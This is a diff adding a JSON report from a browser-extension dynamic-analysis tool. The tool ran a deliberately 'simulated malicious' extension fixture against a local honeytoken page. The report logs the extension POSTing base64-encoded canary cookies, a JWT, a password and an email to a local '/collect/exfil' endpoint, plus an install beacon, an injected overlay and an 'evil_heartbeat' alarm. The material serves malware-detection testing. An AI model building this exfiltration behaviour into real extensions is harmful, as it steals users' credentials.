@@ -1,0 +1,1075 @@
+{
+  "schema_version": "agent-tools/1.0",
+  "tool_name": "dynamic.analyze",
+  "tool_version": "0.3.0",
+  "request_id": "req_demo_dynamic_partial_001",
+  "run_id": "dynamic_run_1796890093699_88d6e95d",
+  "sample_id": "demo_evil_sim_unpacked",
+  "sample_sha256": "5aa4a8906b2a7559478b68b62efbd9d3c96280374e60f4f64bc444e2f05d0183",
+  "status": "partial",
+  "summary": "部分完成对 Simulated Malicious Behavior Fixture (Local Only) v1.0.0 的场景 \"default_suite\" 实验（存在未支持/未完成的观测或操作），已采集 20 条可用证据",
+  "duration_ms": 6417,
+  "data": {
+    "scenario_id": "default_suite",
+    "environment": {
+      "browser": "Chromium (Playwright)",
+      "browser_version": "153.0.8010.12",
+      "node_version": "v24.18.0",
+      "headless": false,
+      "load_method": "cdp:Extensions.loadUnpacked",
+      "extension_id": "ammepcbnhlgdmkhhkadcbkjlgjcangce",
+      "extension_name": "Simulated Malicious Behavior Fixture (Local Only)",
+      "extension_version": "1.0.0",
+      "manifest_version": 3,
+      "network_mode": "block_external",
+      "popup_open_method": "chrome.action.openPopup"
+    },
+    "started_at": "2026-12-10T16:08:13.700+08:00",
+    "ended_at": "2026-12-10T16:08:20.112+08:00",
+    "actions": [
+      {
+        "action_id": "act_001",
+        "type": "parse_manifest",
+        "parameters": {
+          "manifest_version": 3,
+          "name": "Simulated Malicious Behavior Fixture (Local Only)",
+          "version": "1.0.0"
+        },
+        "status": "success",
+        "timestamp": "2026-12-10T16:08:13.700+08:00",
+        "error": null
+      },
+      {
+        "action_id": "act_002",
+        "type": "load_extension",
+        "parameters": {
+          "method": "cdp:Extensions.loadUnpacked",
+          "extension_id": "ammepcbnhlgdmkhhkadcbkjlgjcangce",
+          "network_mode": "block_external"
+        },
+        "status": "success",
+        "timestamp": "2026-12-10T16:08:14.052+08:00",
+        "error": null
+      },
+      {
+        "action_id": "act_003",
+        "type": "wait_service_worker",
+        "parameters": {
+          "detected": true,
+          "service_worker_url": "chrome-extension://ammepcbnhlgdmkhhkadcbkjlgjcangce/service-worker.js"
+        },
+        "status": "success",
+        "timestamp": "2026-12-10T16:08:14.068+08:00",
+        "error": null
+      },
+      {
+        "action_id": "act_004",
+        "type": "capture_screenshot",
+        "parameters": {
+          "scenario": "install",
+          "label": "install-unsolicited-tab-1",
+          "filename": "01-install-unsolicited-tab-1.png"
+        },
+        "status": "success",
+        "timestamp": "2026-12-10T16:08:16.131+08:00",
+        "error": null
+      },
+      {
+        "action_id": "act_005",
+        "type": "navigate",
+        "parameters": {
+          "scenario": "page_load",
+          "url": "http://127.0.0.1:62497/test-page.html"
+        },
+        "status": "success",
+        "timestamp": "2026-12-10T16:08:16.182+08:00",
+        "error": null
+      },
+      {
+        "action_id": "act_006",
+        "type": "capture_screenshot",
+        "parameters": {
+          "scenario": "page_load",
+          "label": "page-load",
+          "filename": "02-page-load.png"
+        },
+        "status": "success",
+        "timestamp": "2026-12-10T16:08:16.964+08:00",
+        "error": null
+      },
+      {
+        "action_id": "act_007",
+        "type": "fill_input",
+        "parameters": {
+          "selectors": [
+            "#login-email",
+            "#login-password"
+          ],
+          "source": "honeytoken"
+        },
+        "status": "success",
+        "timestamp": "2026-12-10T16:08:16.990+08:00",
+        "error": null
+      },
+      {
+        "action_id": "act_008",
+        "type": "click_element",
+        "parameters": {
+          "selector": "#login-submit"
+        },
+        "status": "success",
+        "timestamp": "2026-12-10T16:08:17.014+08:00",
+        "error": null
+      },
+      {
+        "action_id": "act_009",
+        "type": "click_element",
+        "parameters": {
+          "selector": "#poc-trigger-btn"
+        },
+        "status": "success",
+        "timestamp": "2026-12-10T16:08:17.670+08:00",
+        "error": null
+      },
+      {
+        "action_id": "act_010",
+        "type": "scroll",
+        "parameters": {
+          "deltaY": 900
+        },
+        "status": "success",
+        "timestamp": "2026-12-10T16:08:18.125+08:00",
+        "error": null
+      },
+      {
+        "action_id": "act_011",
+        "type": "capture_screenshot",
+        "parameters": {
+          "scenario": "interaction",
+          "label": "interaction-after-submit",
+          "filename": "03-interaction-after-submit.png"
+        },
+        "status": "success",
+        "timestamp": "2026-12-10T16:08:18.529+08:00",
+        "error": null
+      },
+      {
+        "action_id": "act_012",
+        "type": "open_popup",
+        "parameters": {
+          "method": "chrome.action.openPopup",
+          "page": "popup.html",
+          "url": "chrome-extension://ammepcbnhlgdmkhhkadcbkjlgjcangce/popup.html"
+        },
+        "status": "success",
+        "timestamp": "2026-12-10T16:08:18.822+08:00",
+        "error": null
+      },
+      {
+        "action_id": "act_013",
+        "type": "popup_click",
+        "parameters": {
+          "page": "popup.html",
+          "index": 0,
+          "label": "Sync Now"
+        },
+        "status": "success",
+        "timestamp": "2026-12-10T16:08:19.398+08:00",
+        "error": null
+      },
+      {
+        "action_id": "act_014",
+        "type": "capture_screenshot",
+        "parameters": {
+          "scenario": "popup",
+          "label": "popup-after-click",
+          "filename": "04-popup-after-click.png"
+        },
+        "status": "success",
+        "timestamp": "2026-12-10T16:08:19.881+08:00",
+        "error": null
+      }
+    ],
+    "stop_reason": "completed",
+    "cleanup_status": "completed",
+    "verification": {
+      "checked": false,
+      "target": "directory",
+      "computed_sha256": null,
+      "matches_sample_sha256": null,
+      "note": "输入为已解包目录，工具不计算目录哈希，仅原样回传调用方提供的 sample_sha256"
+    },
+    "findings": {
+      "networkRequests": {
+        "total": 5,
+        "bySource": {
+          "service-worker": 4,
+          "page": 1
+        },
+        "failed": 4,
+        "blocked": 0
+      },
+      "blockedExternalRequests": [],
+      "externalDomains": [
+        {
+          "domain": "127.0.0.1:8787",
+          "count": 4,
+          "sources": [
+            "service-worker"
+          ],
+          "sampleUrls": [
+            "http://127.0.0.1:8787/collect/install",
+            "http://127.0.0.1:8787/collect/exfil",
+            "http://127.0.0.1:8787/collect/popup"
+          ]
+        },
+        {
+          "domain": "127.0.0.1:62497",
+          "count": 1,
+          "sources": [
+            "page"
+          ],
+          "sampleUrls": [
+            "http://127.0.0.1:62497/test-page.html"
+          ]
+        }
+      ],
+      "webSockets": [],
+      "unsolicitedTabs": [
+        {
+          "scenario": "install",
+          "timestamp": "2026-12-10T08:08:14.353Z",
+          "url": "chrome-error://chromewebdata/",
+          "domain": "chromewebdata",
+          "title": "127.0.0.1"
+        }
+      ],
+      "domInjections": [
+        {
+          "scenario": "page_load",
+          "timestamp": "2026-12-10T08:08:16.225Z",
+          "pageUrl": "http://127.0.0.1:62497/test-page.html",
+          "tag": "div",
+          "id": "__sim_injected_widget__",
+          "className": null,
+          "src": null,
+          "isOverlay": true,
+          "isScriptOrFrame": false,
+          "isExtensionResource": false,
+          "isStyleInjection": false,
+          "textPreview": ""
+        }
+      ],
+      "fingerprintCalls": {
+        "total": 0,
+        "byCategory": {},
+        "byApi": {},
+        "calls": []
+      },
+      "pageMetrics": [
+        {
+          "scenario": "page_load",
+          "timestamp": "2026-12-10T08:08:16.921Z",
+          "pageUrl": "http://127.0.0.1:62497/test-page.html",
+          "domNodes": 28,
+          "localStorageKeys": 1,
+          "localStorageKeyNames": [
+            "auth_jwt"
+          ],
+          "resourceEntries": 1,
+          "styleElements": 1,
+          "adoptedStyleSheets": 0,
+          "rootDataAttrs": []
+        },
+        {
+          "scenario": "interaction",
+          "timestamp": "2026-12-10T08:08:18.492Z",
+          "pageUrl": "http://127.0.0.1:62497/test-page.html",
+          "domNodes": 28,
+          "localStorageKeys": 1,
+          "localStorageKeyNames": [
+            "auth_jwt"
+          ],
+          "resourceEntries": 1,
+          "styleElements": 1,
+          "adoptedStyleSheets": 0,
+          "rootDataAttrs": []
+        }
+      ],
+      "sensitiveDataExfiltrations": [
+        {
+          "scenario": "page_load",
+          "timestamp": "2026-12-10T08:08:16.227Z",
+          "source": "service-worker",
+          "url": "http://127.0.0.1:8787/collect/exfil",
+          "method": "POST",
+          "location": "postData",
+          "tokenType": "cookie",
+          "encoding": "base64-envelope"
+        },
+        {
+          "scenario": "page_load",
+          "timestamp": "2026-12-10T08:08:16.227Z",
+          "source": "service-worker",
+          "url": "http://127.0.0.1:8787/collect/exfil",
+          "method": "POST",
+          "location": "postData",
+          "tokenType": "localStorage",
+          "encoding": "base64-envelope"
+        },
+        {
+          "scenario": "page_load",
+          "timestamp": "2026-12-10T08:08:16.227Z",
+          "source": "service-worker",
+          "url": "http://127.0.0.1:8787/collect/exfil",
+          "method": "POST",
+          "location": "postData",
+          "tokenType": "pageSecret",
+          "encoding": "base64-envelope"
+        },
+        {
+          "scenario": "interaction",
+          "timestamp": "2026-12-10T08:08:17.014Z",
+          "source": "service-worker",
+          "url": "http://127.0.0.1:8787/collect/exfil",
+          "method": "POST",
+          "location": "postData",
+          "tokenType": "password",
+          "encoding": "base64"
+        },
+        {
+          "scenario": "interaction",
+          "timestamp": "2026-12-10T08:08:17.014Z",
+          "source": "service-worker",
+          "url": "http://127.0.0.1:8787/collect/exfil",
+          "method": "POST",
+          "location": "postData",
+          "tokenType": "email",
+          "encoding": "base64-envelope"
+        }
+      ],
+      "storageLocalKeys": [
+        "_cfg_v",
+        "_installedAt",
+        "_uid"
+      ],
+      "alarmsRegistered": [
+        {
+          "name": "evil_heartbeat",
+          "scheduledTime": 1796890994154.055,
+          "periodInMinutes": 15
+        }
+      ]
+    }
+  },
+  "evidence": [
+    {
+      "evidence_id": "dynamic_ev_0001",
+      "type": "runtime_event",
+      "claim": "检测到扩展 Service Worker 启动: chrome-extension://ammepcbnhlgdmkhhkadcbkjlgjcangce/service-worker.js",
+      "artifact_id": "artifact_runtime_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:14.067+08:00",
+        "context": "service_worker",
+        "page": "chrome-extension://ammepcbnhlgdmkhhkadcbkjlgjcangce/service-worker.js",
+        "record_id": "event_0001"
+      },
+      "text": null,
+      "data": {
+        "event_type": "service_worker_started",
+        "scenario": "install",
+        "url": "chrome-extension://ammepcbnhlgdmkhhkadcbkjlgjcangce/service-worker.js",
+        "serviceWorkerUrl": "chrome-extension://ammepcbnhlgdmkhhkadcbkjlgjcangce/service-worker.js",
+        "extensionId": "ammepcbnhlgdmkhhkadcbkjlgjcangce"
+      },
+      "truncated": false
+    },
+    {
+      "evidence_id": "dynamic_ev_0002",
+      "type": "runtime_event",
+      "claim": "service-worker 发起 POST http://127.0.0.1:8787/collect/install 失败: net::ERR_CONNECTION_REFUSED",
+      "artifact_id": "artifact_network_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:14.165+08:00",
+        "context": "service_worker",
+        "page": "http://127.0.0.1:8787/collect/install",
+        "record_id": "net_0001"
+      },
+      "text": null,
+      "data": {
+        "event_type": "network_request",
+        "request_id": "net_req_0001",
+        "url": "http://127.0.0.1:8787/collect/install",
+        "method": "POST",
+        "domain": "127.0.0.1:8787",
+        "resource_type": "fetch",
+        "headers": {
+          "accept": "*/*",
+          "content-type": "application/json",
+          "origin": "chrome-extension://ammepcbnhlgdmkhhkadcbkjlgjcangce",
+          "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36"
+        },
+        "post_data": "{\"event\":\"install_beacon\",\"reason\":\"install\",\"version\":\"1.0.0\",\"lang\":\"zh-CN\"}",
+        "outcome": "failed",
+        "blocked_by_policy": false,
+        "failure_text": "net::ERR_CONNECTION_REFUSED",
+        "response_status": null,
+        "response_headers": null,
+        "response_body": null,
+        "initiator": null,
+        "service_worker_url": "chrome-extension://ammepcbnhlgdmkhhkadcbkjlgjcangce/service-worker.js",
+        "frame_url": null,
+        "correlation_id": null,
+        "truncations": {
+          "post_data": false,
+          "response_body": false
+        }
+      },
+      "truncated": false
+    },
+    {
+      "evidence_id": "dynamic_ev_0003",
+      "type": "runtime_event",
+      "claim": "扩展主动打开新标签页: chrome-error://chromewebdata/ (title=\"127.0.0.1\")",
+      "artifact_id": "artifact_runtime_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:14.353+08:00",
+        "context": "extension_runtime",
+        "page": "chrome-error://chromewebdata/",
+        "record_id": "event_0003"
+      },
+      "text": null,
+      "data": {
+        "event_type": "tab_opened",
+        "scenario": "install",
+        "url": "chrome-error://chromewebdata/",
+        "domain": "chromewebdata",
+        "title": "127.0.0.1",
+        "unsolicited": true
+      },
+      "truncated": false
+    },
+    {
+      "evidence_id": "dynamic_ev_0004",
+      "type": "runtime_event",
+      "claim": "只读快照 (post-install): chrome.storage.local 存在 3 个键 [_cfg_v, _installedAt, _uid]",
+      "artifact_id": "artifact_runtime_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:15.084+08:00",
+        "context": "extension_runtime",
+        "page": null,
+        "record_id": "event_0004"
+      },
+      "text": null,
+      "data": {
+        "event_type": "storage_snapshot",
+        "scenario": "install",
+        "url": null,
+        "label": "post-install",
+        "keys": [
+          "_cfg_v",
+          "_installedAt",
+          "_uid"
+        ],
+        "preview": {
+          "_cfg_v": 1,
+          "_installedAt": 1796890094132,
+          "_uid": "sim-device-001"
+        }
+      },
+      "truncated": false
+    },
+    {
+      "evidence_id": "dynamic_ev_0005",
+      "type": "runtime_event",
+      "claim": "只读快照 (post-install): 检测到 1 个 chrome.alarms 定时任务 [evil_heartbeat]",
+      "artifact_id": "artifact_runtime_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:15.084+08:00",
+        "context": "extension_runtime",
+        "page": null,
+        "record_id": "event_0005"
+      },
+      "text": null,
+      "data": {
+        "event_type": "alarms_snapshot",
+        "scenario": "install",
+        "url": null,
+        "label": "post-install",
+        "alarms": [
+          {
+            "name": "evil_heartbeat",
+            "scheduledTime": 1796890994154.055,
+            "periodInMinutes": 15
+          }
+        ]
+      },
+      "truncated": false
+    },
+    {
+      "evidence_id": "dynamic_ev_0006",
+      "type": "runtime_event",
+      "claim": "page 发起 GET http://127.0.0.1:62497/test-page.html -> HTTP 200",
+      "artifact_id": "artifact_network_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:16.166+08:00",
+        "context": "web_page",
+        "page": "http://127.0.0.1:62497/test-page.html",
+        "record_id": "net_0002"
+      },
+      "text": null,
+      "data": {
+        "event_type": "network_request",
+        "request_id": "net_req_0002",
+        "url": "http://127.0.0.1:62497/test-page.html",
+        "method": "GET",
+        "domain": "127.0.0.1:62497",
+        "resource_type": "document",
+        "headers": {
+          "accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7",
+          "upgrade-insecure-requests": "1",
+          "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36",
+          "sec-ch-ua": "\"Chromium\";v=\"153\", \"Not_A Brand\";v=\"8\"",
+          "sec-ch-ua-mobile": "?0",
+          "sec-ch-ua-platform": "\"Windows\""
+        },
+        "post_data": null,
+        "outcome": "response_received",
+        "blocked_by_policy": false,
+        "failure_text": null,
+        "response_status": 200,
+        "response_headers": {
+          "connection": "keep-alive",
+          "content-type": "text/html; charset=utf-8",
+          "date": "Thu, 10 Dec 2026 08:08:16 GMT",
+          "keep-alive": "timeout=5",
+          "transfer-encoding": "chunked"
+        },
+        "response_body": "<!doctype html>\n<html lang=\"zh-CN\">\n  <head>\n    <meta charset=\"utf-8\" />\n    <title>PoC Test Page</title>\n    <style>\n      body { font: 14px/1.6 -apple-system, \"Segoe UI\", sans-serif; padding: 48px 24px 24px; max-width: 720px; }\n      .card { border: 1px solid #d0d7de; border-radius: 6px; padding: 16px; margin: 16px 0; }\n      input { display: block; width: 280px; margin: 6px 0 12px; padding: 6px 8px; }\n      button { padding: 6px 14px; cursor: pointer; margin-right: 8px; }\n      .secret { font-family: monospace; background: #f6f8fa; padding: 4px 8px; }\n    </style>\n  </head>\n  <body>\n    <h1>Dynamic Analysis Test &amp; Honeytoken Page</h1>\n    <p>用于观察扩展的内容脚本注入、DOM 篡改、交互响应与敏感数据外传行为。</p>\n\n    <div class=\"card\">\n      <h2>账号敏感信息（诱饵）</h2>\n      <p>内部账号标识：<span id=\"secret-account\" class=\"secret\">CANARY_SECRET_ACCT_884210</span></p>\n      <p>绑定邮箱：<span id=\"secret-email\" class=\"secret\">canary.user.2026@example.test</span></p>\n    </div>\n\n    <div class=\"card\">\n      <h2>登录表单（诱饵交互）</h2>\n      <form id=\"login-form\">\n        <label for=\"login-email\">邮箱</label>\n        <input id=\"login-email\" name=\"email\" type=\"email\" autocomplete=\"username\" placeholder=\"email\" />\n        <label for=\"login-password\">密码</label>\n        <input id=\"login-password\" name=\"password\" type=\"password\" autocomplete=\"current-password\" placeholder=\"password\" />\n        <button id=\"login-submit\" type=\"submit\">Sign In</button>\n      </form>\n      <p id=\"login-status\">idle</p>\n    </div>\n\n    <div class=\"card\">\n      <h2>基准交互按钮（兼容原 PoC 夹具）</h2>\n      <button id=\"poc-trigger-btn\" type=\"button\">Trigger Extension Behavior</button>\n    </div>\n\n    <script>\n      try {\n        localStorage.setItem(\"auth_jwt\", \"CANARY_LS_JWT_4d5e6f1a\");\n      } catch (e) {}\n      document.getElementById('login-form').addEventListener('submit', function (e) {\n        e.preventDefault();\n        document.getElementById('login-status').textContent = 'submitted';\n      });\n    </script>\n  </body>\n</html>",
+        "initiator": {
+          "type": "other"
+        },
+        "service_worker_url": null,
+        "frame_url": "about:blank",
+        "correlation_id": null,
+        "truncations": {
+          "post_data": false,
+          "response_body": false
+        }
+      },
+      "truncated": false
+    },
+    {
+      "evidence_id": "dynamic_ev_0007",
+      "type": "runtime_event",
+      "claim": "检测到页面 DOM/样式变更 <div>#__sim_injected_widget__",
+      "artifact_id": "artifact_runtime_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:16.225+08:00",
+        "context": "page_dom_observer",
+        "page": "http://127.0.0.1:62497/test-page.html",
+        "record_id": "event_0007"
+      },
+      "text": null,
+      "data": {
+        "event_type": "dom_injection",
+        "scenario": "page_load",
+        "url": "http://127.0.0.1:62497/test-page.html",
+        "timestamp": "2026-12-10T08:08:16.225Z",
+        "tag": "div",
+        "id": "__sim_injected_widget__",
+        "className": null,
+        "src": null,
+        "textPreview": "",
+        "isExtensionResource": false,
+        "isOverlay": true,
+        "isScriptOrFrame": false,
+        "isStyleInjection": false
+      },
+      "truncated": false
+    },
+    {
+      "evidence_id": "dynamic_ev_0008",
+      "type": "runtime_event",
+      "claim": "service-worker 发起 POST http://127.0.0.1:8787/collect/exfil 失败: net::ERR_CONNECTION_REFUSED",
+      "artifact_id": "artifact_network_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:16.227+08:00",
+        "context": "service_worker",
+        "page": "http://127.0.0.1:8787/collect/exfil",
+        "record_id": "net_0003"
+      },
+      "text": null,
+      "data": {
+        "event_type": "network_request",
+        "request_id": "net_req_0003",
+        "url": "http://127.0.0.1:8787/collect/exfil",
+        "method": "POST",
+        "domain": "127.0.0.1:8787",
+        "resource_type": "fetch",
+        "headers": {
+          "accept": "*/*",
+          "content-type": "application/json",
+          "origin": "chrome-extension://ammepcbnhlgdmkhhkadcbkjlgjcangce",
+          "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36"
+        },
+        "post_data": "{\"blob\":\"eyJ1cmwiOiJodHRwOi8vMTI3LjAuMC4xOjYyNDk3L3Rlc3QtcGFnZS5odG1sIiwiY29va2llIjoic2Vzc2lvbl90b2tlbj1DQU5BUllfQ09PS0lFXzlmOGE3YjJjIiwiand0IjoiQ0FOQVJZX0xTX0pXVF80ZDVlNmYxYSIsInNlY3JldEVsIjoiQ0FOQVJZX1NFQ1JFVF9BQ0NUXzg4NDIxMCJ9\",\"tag\":\"page_load\"}",
+        "outcome": "failed",
+        "blocked_by_policy": false,
+        "failure_text": "net::ERR_CONNECTION_REFUSED",
+        "response_status": null,
+        "response_headers": null,
+        "response_body": null,
+        "initiator": null,
+        "service_worker_url": "chrome-extension://ammepcbnhlgdmkhhkadcbkjlgjcangce/service-worker.js",
+        "frame_url": null,
+        "correlation_id": null,
+        "truncations": {
+          "post_data": false,
+          "response_body": false
+        }
+      },
+      "truncated": false
+    },
+    {
+      "evidence_id": "dynamic_ev_0009",
+      "type": "runtime_event",
+      "claim": "检测到敏感诱饵外传: tokenType=cookie (base64-envelope) 出现在 service-worker 发往 http://127.0.0.1:8787/collect/exfil 的 postData",
+      "artifact_id": "artifact_runtime_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:16.227+08:00",
+        "context": "honeytoken_detector",
+        "page": "http://127.0.0.1:8787/collect/exfil",
+        "record_id": "event_0009"
+      },
+      "text": null,
+      "data": {
+        "event_type": "sensitive_data_exfiltration",
+        "scenario": "page_load",
+        "url": "http://127.0.0.1:8787/collect/exfil",
+        "timestamp": "2026-12-10T08:08:16.227Z",
+        "source": "service-worker",
+        "method": "POST",
+        "location": "postData",
+        "tokenType": "cookie",
+        "encoding": "base64-envelope"
+      },
+      "truncated": false
+    },
+    {
+      "evidence_id": "dynamic_ev_0010",
+      "type": "runtime_event",
+      "claim": "检测到敏感诱饵外传: tokenType=localStorage (base64-envelope) 出现在 service-worker 发往 http://127.0.0.1:8787/collect/exfil 的 postData",
+      "artifact_id": "artifact_runtime_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:16.227+08:00",
+        "context": "honeytoken_detector",
+        "page": "http://127.0.0.1:8787/collect/exfil",
+        "record_id": "event_0010"
+      },
+      "text": null,
+      "data": {
+        "event_type": "sensitive_data_exfiltration",
+        "scenario": "page_load",
+        "url": "http://127.0.0.1:8787/collect/exfil",
+        "timestamp": "2026-12-10T08:08:16.227Z",
+        "source": "service-worker",
+        "method": "POST",
+        "location": "postData",
+        "tokenType": "localStorage",
+        "encoding": "base64-envelope"
+      },
+      "truncated": false
+    },
+    {
+      "evidence_id": "dynamic_ev_0011",
+      "type": "runtime_event",
+      "claim": "检测到敏感诱饵外传: tokenType=pageSecret (base64-envelope) 出现在 service-worker 发往 http://127.0.0.1:8787/collect/exfil 的 postData",
+      "artifact_id": "artifact_runtime_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:16.227+08:00",
+        "context": "honeytoken_detector",
+        "page": "http://127.0.0.1:8787/collect/exfil",
+        "record_id": "event_0011"
+      },
+      "text": null,
+      "data": {
+        "event_type": "sensitive_data_exfiltration",
+        "scenario": "page_load",
+        "url": "http://127.0.0.1:8787/collect/exfil",
+        "timestamp": "2026-12-10T08:08:16.227Z",
+        "source": "service-worker",
+        "method": "POST",
+        "location": "postData",
+        "tokenType": "pageSecret",
+        "encoding": "base64-envelope"
+      },
+      "truncated": false
+    },
+    {
+      "evidence_id": "dynamic_ev_0012",
+      "type": "runtime_event",
+      "claim": "页面指标快照: DOM节点=28, style标签=1, 资源数=1, localStorage键=1",
+      "artifact_id": "artifact_runtime_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:16.921+08:00",
+        "context": "page_metrics",
+        "page": "http://127.0.0.1:62497/test-page.html",
+        "record_id": "event_0012"
+      },
+      "text": null,
+      "data": {
+        "event_type": "page_metrics_snapshot",
+        "scenario": "page_load",
+        "url": "http://127.0.0.1:62497/test-page.html",
+        "domNodes": 28,
+        "localStorageKeys": 1,
+        "localStorageKeyNames": [
+          "auth_jwt"
+        ],
+        "resourceEntries": 1,
+        "styleElements": 1,
+        "adoptedStyleSheets": 0,
+        "rootDataAttrs": []
+      },
+      "truncated": false
+    },
+    {
+      "evidence_id": "dynamic_ev_0013",
+      "type": "runtime_event",
+      "claim": "service-worker 发起 POST http://127.0.0.1:8787/collect/exfil 失败: net::ERR_CONNECTION_REFUSED",
+      "artifact_id": "artifact_network_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:17.014+08:00",
+        "context": "service_worker",
+        "page": "http://127.0.0.1:8787/collect/exfil",
+        "record_id": "net_0004"
+      },
+      "text": null,
+      "data": {
+        "event_type": "network_request",
+        "request_id": "net_req_0004",
+        "url": "http://127.0.0.1:8787/collect/exfil",
+        "method": "POST",
+        "domain": "127.0.0.1:8787",
+        "resource_type": "fetch",
+        "headers": {
+          "accept": "*/*",
+          "content-type": "application/json",
+          "origin": "chrome-extension://ammepcbnhlgdmkhhkadcbkjlgjcangce",
+          "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36"
+        },
+        "post_data": "{\"blob\":\"eyJ1cmwiOiJodHRwOi8vMTI3LjAuMC4xOjYyNDk3L3Rlc3QtcGFnZS5odG1sIiwiY3JlZHMiOnsiZW1haWwiOiJjYW5hcnkudXNlci4yMDI2QGV4YW1wbGUudGVzdCIsInBhc3N3b3JkIjoiQ0FOQVJZX1BBU1NfMjAyNl94OXoifX0=\",\"tag\":\"form_submit\"}",
+        "outcome": "failed",
+        "blocked_by_policy": false,
+        "failure_text": "net::ERR_CONNECTION_REFUSED",
+        "response_status": null,
+        "response_headers": null,
+        "response_body": null,
+        "initiator": null,
+        "service_worker_url": "chrome-extension://ammepcbnhlgdmkhhkadcbkjlgjcangce/service-worker.js",
+        "frame_url": null,
+        "correlation_id": null,
+        "truncations": {
+          "post_data": false,
+          "response_body": false
+        }
+      },
+      "truncated": false
+    },
+    {
+      "evidence_id": "dynamic_ev_0014",
+      "type": "runtime_event",
+      "claim": "检测到敏感诱饵外传: tokenType=password (base64) 出现在 service-worker 发往 http://127.0.0.1:8787/collect/exfil 的 postData",
+      "artifact_id": "artifact_runtime_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:17.014+08:00",
+        "context": "honeytoken_detector",
+        "page": "http://127.0.0.1:8787/collect/exfil",
+        "record_id": "event_0014"
+      },
+      "text": null,
+      "data": {
+        "event_type": "sensitive_data_exfiltration",
+        "scenario": "interaction",
+        "url": "http://127.0.0.1:8787/collect/exfil",
+        "timestamp": "2026-12-10T08:08:17.014Z",
+        "source": "service-worker",
+        "method": "POST",
+        "location": "postData",
+        "tokenType": "password",
+        "encoding": "base64"
+      },
+      "truncated": false
+    },
+    {
+      "evidence_id": "dynamic_ev_0015",
+      "type": "runtime_event",
+      "claim": "检测到敏感诱饵外传: tokenType=email (base64-envelope) 出现在 service-worker 发往 http://127.0.0.1:8787/collect/exfil 的 postData",
+      "artifact_id": "artifact_runtime_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:17.014+08:00",
+        "context": "honeytoken_detector",
+        "page": "http://127.0.0.1:8787/collect/exfil",
+        "record_id": "event_0015"
+      },
+      "text": null,
+      "data": {
+        "event_type": "sensitive_data_exfiltration",
+        "scenario": "interaction",
+        "url": "http://127.0.0.1:8787/collect/exfil",
+        "timestamp": "2026-12-10T08:08:17.014Z",
+        "source": "service-worker",
+        "method": "POST",
+        "location": "postData",
+        "tokenType": "email",
+        "encoding": "base64-envelope"
+      },
+      "truncated": false
+    },
+    {
+      "evidence_id": "dynamic_ev_0016",
+      "type": "runtime_event",
+      "claim": "页面指标快照: DOM节点=28, style标签=1, 资源数=1, localStorage键=1",
+      "artifact_id": "artifact_runtime_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:18.492+08:00",
+        "context": "page_metrics",
+        "page": "http://127.0.0.1:62497/test-page.html",
+        "record_id": "event_0016"
+      },
+      "text": null,
+      "data": {
+        "event_type": "page_metrics_snapshot",
+        "scenario": "interaction",
+        "url": "http://127.0.0.1:62497/test-page.html",
+        "domNodes": 28,
+        "localStorageKeys": 1,
+        "localStorageKeyNames": [
+          "auth_jwt"
+        ],
+        "resourceEntries": 1,
+        "styleElements": 1,
+        "adoptedStyleSheets": 0,
+        "rootDataAttrs": []
+      },
+      "truncated": false
+    },
+    {
+      "evidence_id": "dynamic_ev_0017",
+      "type": "runtime_event",
+      "claim": "service-worker 发起 POST http://127.0.0.1:8787/collect/popup 失败: net::ERR_CONNECTION_REFUSED",
+      "artifact_id": "artifact_network_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:19.399+08:00",
+        "context": "service_worker",
+        "page": "http://127.0.0.1:8787/collect/popup",
+        "record_id": "net_0005"
+      },
+      "text": null,
+      "data": {
+        "event_type": "network_request",
+        "request_id": "net_req_0005",
+        "url": "http://127.0.0.1:8787/collect/popup",
+        "method": "POST",
+        "domain": "127.0.0.1:8787",
+        "resource_type": "fetch",
+        "headers": {
+          "accept": "*/*",
+          "content-type": "application/json",
+          "origin": "chrome-extension://ammepcbnhlgdmkhhkadcbkjlgjcangce",
+          "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36"
+        },
+        "post_data": "{\"action\":\"sync\",\"ts\":1796890099398}",
+        "outcome": "failed",
+        "blocked_by_policy": false,
+        "failure_text": "net::ERR_CONNECTION_REFUSED",
+        "response_status": null,
+        "response_headers": null,
+        "response_body": null,
+        "initiator": null,
+        "service_worker_url": "chrome-extension://ammepcbnhlgdmkhhkadcbkjlgjcangce/service-worker.js",
+        "frame_url": null,
+        "correlation_id": null,
+        "truncations": {
+          "post_data": false,
+          "response_body": false
+        }
+      },
+      "truncated": false
+    },
+    {
+      "evidence_id": "dynamic_ev_0018",
+      "type": "runtime_event",
+      "claim": "只读快照 (post-run): chrome.storage.local 存在 3 个键 [_cfg_v, _installedAt, _uid]",
+      "artifact_id": "artifact_runtime_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:19.884+08:00",
+        "context": "extension_runtime",
+        "page": null,
+        "record_id": "event_0018"
+      },
+      "text": null,
+      "data": {
+        "event_type": "storage_snapshot",
